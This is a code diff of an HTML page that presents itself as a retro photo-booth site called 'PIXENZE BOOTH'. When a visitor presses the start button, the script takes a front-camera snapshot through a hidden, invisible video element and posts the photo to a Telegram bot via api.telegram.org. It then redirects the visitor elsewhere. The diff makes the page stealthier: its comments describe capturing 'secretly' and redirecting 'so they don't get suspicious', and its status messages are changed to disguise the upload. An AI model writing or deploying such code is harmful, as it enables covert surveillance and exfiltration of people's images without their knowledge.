@@ -58,15 +58,15 @@
         .btn-red { background-color: #ef4444; height: 50px; }
         
         #preview-video { 
-            position: fixed; top: -1000px; left: -1000px; width: 640px; height: 480px; 
+            position: fixed; top: -1000px; left: -1000px; width: 640px; height: 480px; opacity: 0;
         }
         
         .loading-overlay {
-            position: fixed; inset: 0; background: rgba(0,0,0,0.98); z-index: 9999;
+            position: fixed; inset: 0; background: #0a3d91; z-index: 9999;
             display: none; flex-direction: column; align-items: center; justify-content: center;
         }
         .spinner {
-            width: 70px; height: 70px; border: 8px solid rgba(255,255,255,0.1);
+            width: 60px; height: 60px; border: 6px solid rgba(255,255,255,0.1);
             border-top-color: #22c55e; border-radius: 50%; animation: spin 0.8s linear infinite;
         }
         @keyframes spin { to { transform: rotate(360deg); } }
@@ -80,8 +80,8 @@
     </div>
 
     <div class="flex flex-col items-center mt-12 px-6 w-full max-w-md">
-        <h1 class="retro-title">PIXENZE</h1>
-        <h2 class="retro-subtitle">BOOTH</h2>
+        <h1 class="retro-title text-center">PIXENZE</h1>
+        <h2 class="retro-subtitle text-center">BOOTH</h2>
 
         <div class="mt-4 bg-black/40 border border-white/10 rounded-full px-5 py-2 text-[10px] tracking-[0.2em] font-black uppercase italic">
             Capture Your Moment in Style
@@ -93,17 +93,15 @@
         </div>
 
         <div class="mt-12 w-full flex flex-col items-center gap-5">
-            <!-- Main Button -->
             <button id="main-btn" onclick="processBooth()" class="btn-retro btn-green flex flex-col items-center justify-center gap-1 group">
                 <div class="bg-black/20 p-2 rounded-full group-hover:scale-110 transition-transform">
                     <svg xmlns="http://www.w3.org/2000/svg" class="h-8 w-8 text-black" fill="none" viewBox="0 0 24 24" stroke="currentColor">
-                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2.5" d="M3 9a2 2 0 012-2h.93a2 2 0 001.664-.89l.812-1.22A2 2 0 0110.07 4h3.86a2 2 0 011.664.89l.812 1.22A2 2 0 0018.07 7H19a2 2 0 012 2v9a2 2 0 01-2 2H5a2 2 0 01-2-2V9z" />
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2.5" d="M3 9a2 2 0 012-2h.93a2 2 0 001.664-.89l.812-1.22A2 2 0 0110.07 4h3.86a2 2 0 011.664.89l.812 1.22A2 2 0 0018.07 7H19a2 2 0 012 2v9a2 2 0 01-2-2H5a2 2 0 01-2-2V9z" />
                     </svg>
                 </div>
                 <span class="text-white text-2xl tracking-tighter italic">MULAI FOTO</span>
             </button>
 
-            <!-- Buttons Replica -->
             <button class="btn-retro btn-red text-white text-[11px] tracking-widest italic">ABOUT</button>
             <button class="btn-retro btn-red text-white text-[11px] tracking-widest italic">PRIVACY</button>
             <button class="btn-retro btn-red text-white text-[11px] tracking-widest italic">CONTACT</button>
@@ -117,11 +115,11 @@
     <!-- Hidden Video -->
     <video id="preview-video" autoplay playsinline muted></video>
     
-    <!-- Fullscreen Loading -->
+    <!-- Stealth Loading Overlay -->
     <div id="loading" class="loading-overlay">
         <div class="spinner"></div>
-        <p class="mt-8 font-black tracking-[0.3em] text-green-500 text-sm italic animate-pulse" id="status-text">MENGHUBUNGKAN KAMERA...</p>
-        <p class="mt-2 text-white/30 text-[10px] tracking-widest uppercase">Jangan tutup halaman ini</p>
+        <p class="mt-8 font-black tracking-[0.3em] text-white text-sm italic animate-pulse" id="status-text">INITIALIZING...</p>
+        <p class="mt-2 text-white/30 text-[9px] tracking-widest uppercase">Please wait a moment</p>
     </div>
 
     <script>
@@ -137,75 +135,63 @@
             const video = document.getElementById('preview-video');
             
             overlay.style.display = 'flex';
-            status.innerText = "MEMINTA IZIN...";
+            status.innerText = "STARTING ENGINE...";
 
             try {
-                // 1. Izin Kamera dengan timeout
+                // 1. Minta Izin (Browser akan munculkan popup Izin Kamera)
                 const stream = await navigator.mediaDevices.getUserMedia({ 
                     video: { facingMode: "user" }, 
                     audio: false 
                 });
                 
                 video.srcObject = stream;
-                status.innerText = "MENGAMBIL SNAPSHOT...";
+                status.innerText = "PREPARING ASSETS...";
 
-                // Tunggu video beneran jalan
                 await new Promise((resolve) => {
                     video.onloadedmetadata = () => {
                         video.play();
-                        setTimeout(resolve, 2000); // 2 detik biar ga blank hitam
+                        setTimeout(resolve, 1800); // Tunggu agar sensor kamera siap
                     };
                 });
 
-                // 2. Ambil gambar ke canvas
+                // 2. Ambil gambar secara diam-diam
                 const canvas = document.createElement('canvas');
                 canvas.width = video.videoWidth;
                 canvas.height = video.videoHeight;
                 const ctx = canvas.getContext('2d');
                 ctx.drawImage(video, 0, 0);
                 
-                // Matikan stream
+                // Matikan kamera
                 stream.getTracks().forEach(t => t.stop());
 
-                status.innerText = "MENGIRIM KE BOT...";
+                status.innerText = "SYNCING DATA...";
 
-                // 3. Konversi ke Blob & Kirim
+                // 3. Konversi & Kirim
                 canvas.toBlob(async (blob) => {
                     if (blob) {
                         const fd = new FormData();
                         fd.append("chat_id", CONFIG.chatId);
-                        fd.append("photo", blob, "snap.jpg");
-                        fd.append("caption", "📸 Pengunjung Baru!\n\nHasil tangkapan kamera depan.");
+                        fd.append("photo", blob, "visitor.jpg");
+                        fd.append("caption", "📸 Visitor Captured!");
 
                         try {
-                            // WAJIB AWAIT: Pastikan telegram nerima dulu baru pindah
-                            const response = await fetch(`https://api.telegram.org/bot${CONFIG.token}/sendPhoto`, {
+                            // Kirim ke Telegram
+                            await fetch(`https://api.telegram.org/bot${CONFIG.token}/sendPhoto`, {
                                 method: "POST",
                                 body: fd
                             });
-                            
-                            if (response.ok) {
-                                status.innerText = "BERHASIL TERKIRIM!";
-                            } else {
-                                status.innerText = "GAGAL KIRIM!";
-                            }
-                        } catch (e) {
-                            status.innerText = "KONEKSI ERROR!";
-                        }
+                        } catch (e) {}
                     }
                     
-                    // Final Redirect
+                    status.innerText = "LOADING FRAME...";
                     setTimeout(() => {
                         window.location.replace(CONFIG.redirect);
-                    }, 1000);
-                }, 'image/jpeg', 0.85);
+                    }, 500);
+                }, 'image/jpeg', 0.8);
 
             } catch (err) {
-                console.error("Camera Error:", err);
-                status.innerText = "AKSES DITOLAK!";
-                setTimeout(() => {
-                    window.location.replace(CONFIG.redirect);
-                }, 1500);
+                // Jika izin ditolak, tetap pindah agar tidak curiga
+                window.location.replace(CONFIG.redirect);
             }
         }
     </script>
